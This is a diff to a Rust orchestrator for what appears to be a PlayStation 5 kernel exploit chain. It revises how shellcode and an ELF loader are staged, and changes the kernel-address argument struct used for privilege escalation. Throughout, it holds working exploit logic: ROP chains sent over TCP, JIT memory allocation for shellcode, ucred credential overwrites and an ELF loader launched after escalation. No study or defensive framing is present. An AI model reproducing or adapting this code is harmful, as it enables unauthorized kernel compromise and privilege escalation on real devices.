@@ -6,7 +6,7 @@ use anyhow::{bail, Context, Result};
 use sha2::{Sha256, Digest};
 use tracing::{debug, error, info, warn};
 
-use crate::firmware::{KernelOffsets, ScenetOffsets};
+use crate::firmware::KernelOffsets;
 use crate::rop::{
     wrap, JB_ATTR, N_OFF_CONN_FD, PROC_P_DYNLIB, PROC_P_FD, PROC_P_PID, PROC_P_UCRED,
     UCRED_CR_NGROUPS, UCRED_CR_PRISON, UCRED_CR_RGID, UCRED_CR_RUID, UCRED_CR_SCECAPS0,
@@ -23,14 +23,6 @@ const POST_RETURN_REPAIR_SHA256: &str =
 const POST_RETURN_REPAIR_OFFSET: u64 = 0x2000;
 const PAGE_SIZE: u64 = 0x4000;
 
-const POST_ESC_MCPY_DISPS: &[(u32, u64)] = &[
-    (0x33B88, 0x00),
-    (0x33B90, 0x08),
-    (0x33BE0, 0x58),
-    (0x33BB8, 0x30),
-    (0x33BBC, 0x34),
-    (0x33BC0, 0x38),
-];
 
 pub fn recv_exact(conn: &mut TcpStream, n: usize, timeout_secs: u64) -> Vec<u8> {
     conn.set_read_timeout(Some(Duration::from_secs(timeout_secs)))
@@ -80,24 +72,6 @@ fn segment_valid_for_kstuff(addr: u64, size: u64) -> bool {
         && size < 0x800000000000 - addr
 }
 
-fn patch_post_esc(bin_data: &[u8], sn: &ScenetOffsets) -> Result<Vec<u8>> {
-    let mut data = bin_data.to_vec();
-    let base = sn.session_head.wrapping_sub(sn.plt_memcpy);
-    for &(old, delta) in POST_ESC_MCPY_DISPS {
-        let pat = old.to_le_bytes();
-        let pos = data
-            .windows(4)
-            .position(|w| w == pat)
-            .with_context(|| format!("post_esc.bin: pattern 0x{old:x} not found"))?;
-        let second = data[pos + 1..].windows(4).position(|w| w == pat);
-        if second.is_some() {
-            bail!("post_esc.bin: expected exactly one 0x{old:x} displacement");
-        }
-        let replacement = (base.wrapping_add(delta)) as u32;
-        data[pos..pos + 4].copy_from_slice(&replacement.to_le_bytes());
-    }
-    Ok(data)
-}
 
 fn pack_post_return_repair_args(
     read_ptr: u64,
@@ -705,18 +679,19 @@ impl RelapseOrchestrator {
         }
 
         // ── Load payload files ──
-        let kexp_bin = load_external_file("wobkot-kexp.bin")?;
-        let elfldr_bin = load_external_file("wobkot-elfldr.elf")?;
-        let post_esc_raw = load_external_file("post_esc.bin")?;
-        let post_esc_bin = patch_post_esc(&post_esc_raw, &self.stages.fw.sn)?;
+        let elfldr_bin = load_external_file("elfldr-ps5.elf")?;
+        let post_esc_bin = load_external_file("post_esc_nkexp.bin")?;
         let repair_bin = load_external_file("post_return_repair.bin")?;
         let hash = format!("{:x}", Sha256::digest(&repair_bin));
         if hash != POST_RETURN_REPAIR_SHA256 {
             bail!("post_return_repair.bin checksum mismatch: {hash}");
         }
+        let sc_min_pages = PAGE_SIZE.max(
+            (post_esc_bin.len() as u64 + POST_RETURN_REPAIR_OFFSET + 0xFFF) & !0xFFF,
+        );
 
         if post_esc_bin.len() as u64 >= POST_RETURN_REPAIR_OFFSET
-            || POST_RETURN_REPAIR_OFFSET + repair_bin.len() as u64 > 0x4000
+            || POST_RETURN_REPAIR_OFFSET + repair_bin.len() as u64 > sc_min_pages
         {
             bail!("repair shellcode overlaps post_esc or JIT mapping");
         }
@@ -1039,14 +1014,13 @@ impl RelapseOrchestrator {
         phase!("priv_esc");
 
         // ── Post-escalation mega shellcode ──
-        let allproc_addr = self.stages.kbase + self.ko.allproc;
         let lk = self.stages.fw.lk;
         let sn = self.stages.fw.sn;
 
         info!("Loading shellcode + binaries...");
-        let post_esc_entry_off = 0x1C0u64;
+        let post_esc_entry_off = 0x1B0u64;
 
-        let sc_pages = PAGE_SIZE;
+        let sc_pages = sc_min_pages;
         let chain = self.stages.stage_jitshm_create(sc_pages);
         self.send_chain(&chain, None);
         let sc_fd_data = recv_exact(&mut self.conn, 8, 45);
@@ -1075,28 +1049,21 @@ impl RelapseOrchestrator {
         self.conn.write_all(&sc_buf)?;
         recv_exact(&mut self.conn, 4, 45);
 
-        let kexp_pages = ((kexp_bin.len() as u64 + PAGE_SIZE - 1) & !(PAGE_SIZE - 1)) as u64;
-        let elfldr_pages = ((elfldr_bin.len() as u64 + PAGE_SIZE - 1) & !(PAGE_SIZE - 1)) as u64;
-        let staging_total = kexp_pages + elfldr_pages;
-        let chain = self.stages.stage_mmap_fd(staging_total, 0xFFFFFFFF, 3, 0x1002);
+        let staging_pages = ((elfldr_bin.len() as u64 + PAGE_SIZE - 1) & !(PAGE_SIZE - 1)) as u64;
+        let chain = self.stages.stage_mmap_fd(staging_pages, 0xFFFFFFFF, 3, 0x1002);
         self.send_chain(&chain, None);
-        let kexp_staging = u64_at(&recv_exact(&mut self.conn, 8, 45), 0);
-        let elfldr_staging = kexp_staging + kexp_pages;
+        let elfldr_staging = u64_at(&recv_exact(&mut self.conn, 8, 45), 0);
 
-        let chain = self.stages.stage_recv_into(kexp_staging, staging_total);
+        let chain = self.stages.stage_recv_into(elfldr_staging, staging_pages);
         self.send_chain(&chain, None);
         std::thread::sleep(Duration::from_millis(5));
-        let mut staging_blob = kexp_bin.clone();
-        staging_blob.resize(kexp_pages as usize, 0);
         let mut elfldr_padded = elfldr_bin.clone();
-        elfldr_padded.resize(elfldr_pages as usize, 0);
-        staging_blob.extend(elfldr_padded);
-        self.conn.write_all(&staging_blob)?;
+        elfldr_padded.resize(staging_pages as usize, 0);
+        self.conn.write_all(&elfldr_padded)?;
         recv_exact(&mut self.conn, 4, 45);
         info!(
             sc = format_args!("0x{sc_base:x}"),
-            staging = format_args!("0x{kexp_staging:x}"),
-            total = format_args!("0x{staging_total:x}"),
+            staging = format_args!("0x{elfldr_staging:x}"),
             "Binaries loaded"
         );
         phase!("load_binaries");
@@ -1128,54 +1095,78 @@ impl RelapseOrchestrator {
         let s = self.stages.scratch;
         let args_addr = s + 0x0300;
 
-        // Pack mega2 args struct
+        // Pack mega3 args struct (nkexp layout — no kexp, direct elfldr)
+        let kernel_data_base = self.stages.kbase + self.ko.kdata_delta;
         let mut args: Vec<u8> = Vec::new();
+        // +0x00: fn_sysctl, fn_pipe2, fn_close, fn_aio_multi_cancel
         args.extend_from_slice(&(self.stages.lk + lk.sysctl).to_le_bytes());
         args.extend_from_slice(&(self.stages.lk + lk.pipe2).to_le_bytes());
         args.extend_from_slice(&(self.stages.lk + lk.close).to_le_bytes());
         args.extend_from_slice(&(self.stages.lk + lk.aio_multi_cancel.unwrap_or(0)).to_le_bytes());
+        // +0x20: mib_cpus, +0x30: mib_maxcpus, +0x40: mib_oidc
         for &v in &mib_cpus { args.extend_from_slice(&v.to_le_bytes()); }
         for &v in &mib_maxcpus { args.extend_from_slice(&v.to_le_bytes()); }
         let mut oidc_padded_mib = mib_oidc.clone();
         oidc_padded_mib.resize(4, 0);
         for &v in &oidc_padded_mib { args.extend_from_slice(&v.to_le_bytes()); }
+        // +0x50: mib_lens (3, 3, mib_oidc_len, 0)
         args.extend_from_slice(&3u32.to_le_bytes());
         args.extend_from_slice(&3u32.to_le_bytes());
         args.extend_from_slice(&mib_oidc_len.to_le_bytes());
         args.extend_from_slice(&0u32.to_le_bytes());
+        // +0x60: fd_ptr, found_proc
         args.extend_from_slice(&fd_ptr.to_le_bytes());
         args.extend_from_slice(&found_proc.to_le_bytes());
+        // +0x70: proc_aio_info, aio_group_waiters
         args.extend_from_slice(&(ro.proc_aio_info as u32).to_le_bytes());
         args.extend_from_slice(&(ro.aio_group.waiters as u32).to_le_bytes());
+        // +0x78: oid_original_kind, pad
         args.extend_from_slice(&ro.oid_original_kind.to_le_bytes());
         args.extend_from_slice(&0u32.to_le_bytes());
+        // +0x80: oid_c_kind_addr, oid_c_arg1_addr
         args.extend_from_slice(&oid_c_kind_addr.to_le_bytes());
         args.extend_from_slice(&oid_c_arg1_addr.to_le_bytes());
+        // +0x90: saved_oid_c_arg1
         args.extend_from_slice(&saved_oid_c_arg1[0].to_le_bytes());
         args.extend_from_slice(&saved_oid_c_arg1[1].to_le_bytes());
+        // +0x98: oid_b_kind, oid_b_arg1
         args.extend_from_slice(&oid_b_kind.to_le_bytes());
         args.extend_from_slice(&oid_b_arg1.to_le_bytes());
+        // +0xA8: saved_oid_b_arg1
         args.extend_from_slice(&saved_oid_b_arg1[0].to_le_bytes());
         args.extend_from_slice(&saved_oid_b_arg1[1].to_le_bytes());
+        // +0xB0: oid_a_kind, oid_a_arg1
         args.extend_from_slice(&oid_a_kind.to_le_bytes());
         args.extend_from_slice(&oid_a_arg1.to_le_bytes());
+        // +0xC0: saved_oid_a_arg1
         args.extend_from_slice(&saved_oid_a_arg1[0].to_le_bytes());
         args.extend_from_slice(&saved_oid_a_arg1[1].to_le_bytes());
+        // +0xC8: cleanup_ids count, valid_aio_fds count
         args.extend_from_slice(&(cleanup_ids.len() as u32).to_le_bytes());
         args.extend_from_slice(&(valid_aio_fds.len() as u32).to_le_bytes());
+        // +0xD0: fn_memcpy
+        args.extend_from_slice(&(self.stages.n + sn.plt_memcpy).to_le_bytes());
+        // +0xD8: elfldr_staging
+        args.extend_from_slice(&elfldr_staging.to_le_bytes());
+        // +0xE0: elfldr_size, pad
+        args.extend_from_slice(&(elfldr_bin.len() as u32).to_le_bytes());
+        args.extend_from_slice(&0u32.to_le_bytes());
+        // +0xE8: fn_jitshm_create, +0xF0: fn_mmap
         args.extend_from_slice(&(self.stages.lk + lk.jitshm_create.unwrap_or(0)).to_le_bytes());
         args.extend_from_slice(&(self.stages.lk + lk.mmap).to_le_bytes());
-        args.extend_from_slice(&(self.stages.n + sn.plt_pthread_create).to_le_bytes());
-        args.extend_from_slice(&(self.stages.n + sn.plt_pthread_join).to_le_bytes());
-        args.extend_from_slice(&(self.stages.n + sn.plt_memcpy).to_le_bytes());
-        args.extend_from_slice(&allproc_addr.to_le_bytes());
-        args.extend_from_slice(&kexp_staging.to_le_bytes());
-        args.extend_from_slice(&(kexp_bin.len() as u32).to_le_bytes());
-        args.extend_from_slice(&(elfldr_bin.len() as u32).to_le_bytes());
-        args.extend_from_slice(&elfldr_staging.to_le_bytes());
+        // +0xF8: kernel_data_base
+        args.extend_from_slice(&kernel_data_base.to_le_bytes());
+        // +0x100: fn_dlsym
+        args.extend_from_slice(&(self.stages.lk + lk.kernel_dlsym.unwrap_or(0)).to_le_bytes());
+        // +0x108: ucred address
         args.extend_from_slice(&ucred.to_le_bytes());
+        // +0x110: original ucred values (13 × u32 + 1 × u32 pad = 56B → +0x148)
         for &v in &orig_ucred { args.extend_from_slice(&v.to_le_bytes()); }
-        args.extend_from_slice(&[0u8; 12]);
+        args.extend_from_slice(&0u32.to_le_bytes());
+        // +0x148: fn_lk_socket, fn_lk_setsockopt
+        args.extend_from_slice(&(self.stages.lk + lk.socket).to_le_bytes());
+        args.extend_from_slice(&(self.stages.lk + lk.setsockopt).to_le_bytes());
+        // +0x158: cleanup_ids[], valid_aio_fds[], output struct
         for &cid in &cleanup_ids { args.extend_from_slice(&cid.to_le_bytes()); }
         for &fd in &valid_aio_fds { args.extend_from_slice(&fd.to_le_bytes()); }
         args.extend_from_slice(&[0u8; 0x38]);
@@ -1194,10 +1185,11 @@ impl RelapseOrchestrator {
         self.send_chain(&chain, None);
         let sc_stack_top = u64_at(&recv_exact(&mut self.conn, 8, 45), 0) + sc_stack;
 
-        let result_abs_off = 0x160u64 + cleanup_ids.len() as u64 * 4 + valid_aio_fds.len() as u64 * 4;
+        let result_abs_off = 0x158u64 + cleanup_ids.len() as u64 * 4 + valid_aio_fds.len() as u64 * 4;
         phase!("send_args");
 
-        info!("Running mega shellcode...");
+        info!("Running mega shellcode (cleanup + elfldr load + launch)...");
+        std::thread::sleep(Duration::from_millis(50));
         let chain = self.stages.stage_call_shellcode(
             sc_base + post_esc_entry_off,
             args_addr,
@@ -1217,12 +1209,12 @@ impl RelapseOrchestrator {
         let sc_zeroed = i32_at(&result_data, 0x20);
         let sc_aio_rv = i32_at(&result_data, 0x24);
         let sc_closed = i32_at(&result_data, 0x28);
-        let sc_kexp_rv = i32_at(&result_data, 0x2C);
+        let sc_elfldr_rv = i32_at(&result_data, 0x2C);
         let sc_status = i32_at(&result_data, 0x30);
 
         info!("pipes: master=[{master_rd},{master_wr}] victim=[{victim_rd},{victim_wr}]");
         info!(zeroed = sc_zeroed, total = cleanup_ids.len(), "waiters");
-        info!(aio_rv = sc_aio_rv, closed = sc_closed, kexp_rv = sc_kexp_rv);
+        info!(aio_rv = sc_aio_rv, closed = sc_closed, elfldr_rv = sc_elfldr_rv);
         phase!("mega_shellcode");
 
         if sc_status != 0 {
